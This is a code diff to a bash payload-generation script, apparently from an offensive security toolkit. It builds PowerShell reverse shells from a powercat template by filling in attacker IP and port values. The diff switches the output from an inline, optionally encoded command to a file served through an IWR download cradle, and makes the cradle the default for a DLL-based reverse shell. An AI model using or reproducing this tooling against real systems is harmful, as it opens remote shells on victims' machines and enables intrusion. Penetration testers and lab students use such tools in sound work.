@@ -93,16 +93,14 @@ get_powercat_reverse_shell() {
         host_ip=$(get_host_ip)  # Function to get the host IP address
     fi
     cp /usr/share/windows-resources/powercat/powercat.ps1 .
-    reverse_shell=$(cat $SCRIPTDIR/../ps1/reverse_shell_powercat.ps1 |sed -E 's/\$\{http_ip\}/'$http_ip'/g' | sed -E 's/\$\{http_port\}/'$http_port'/g' | sed -E 's/\$\{host_port\}/'$host_port'/g' | sed -E 's/\$\{host_ip\}/'$host_ip'/g' )
-    reverse_shell=$(echo "$reverse_shell" | tr '\n' ' ' | sed -E 's/[[:space:]][[:space:]]+/\ /g')
-    if [[ ! -z $background_shell ]] && [[ "$background_shell" == "false" ]]; then
-        reverse_shell=$(echo "$reverse_shell" | sed -E 's/\$background = \$true/\$background = \$false/g')
-    fi
-    if [ "$encode_shell" == "false" ]; then
-        echo "$reverse_shell"
-        return 0
-    fi
-    echo $(encode_powershell "$reverse_shell")
+    local target_psfile="reverse_shell_powercat_${host_ip}_${host_port}.ps1"
+    cp $SCRIPTDIR/../ps1/reverse_shell_powercat.ps1 $target_psfile
+    sed -E -i 's/\$\{http_ip\}/'$http_ip'/g' $target_psfile 
+    sed -E -i 's/\$\{http_port\}/'$http_port'/g' $target_psfile
+    sed -E -i 's/\$\{host_port\}/'$host_port'/g' $target_psfile
+    sed -E -i 's/\$\{host_ip\}/'$host_ip'/g' $target_psfile
+    output_cmd=$(generate_iwr_cradle "$target_psfile")
+    echo "$output_cmd"
 }
 
 
@@ -277,8 +275,8 @@ create_reverse_shell_with_target_dll() {
     sed -i -E 's/\{http_port\}/'"$http_port"'/g' $target_psfile
     sed -i -E "s/\{payload_file\}/$payload_file/g" $target_psfile
     sed -i -E "s/\{payload_class\}/$payload_class/g" $target_psfile
-    sed -i -E "s/\{payload_method\}/$payload_method/g" $target_psfile    
-    if [[ $reverse_shell_option == *"cradle"* ]]; then
+    sed -i -E "s/\{payload_method\}/$payload_method/g" $target_psfile
+    if [[ -z "$reverse_shell_option" ]] || [[ $reverse_shell_option == *"cradle"* ]]; then
        output_cmd=$(generate_iwr_cradle "$target_psfile")
     else
         output_cmd=$(cat $target_psfile)
